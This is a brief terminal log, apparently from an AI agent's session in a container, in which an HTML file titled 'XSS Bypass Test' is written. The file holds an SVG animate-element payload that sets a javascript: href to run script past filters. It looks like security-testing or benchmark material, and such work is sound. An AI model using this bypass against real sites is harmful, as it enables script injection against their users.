@@ -1,0 +1,18 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <svg>
+>         <animate attributeName="href" values="javascript:alert('XSS')" begin="0s" dur="0.1s" fill="freeze" />
+>         <use href="#x" />
+>     </svg>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
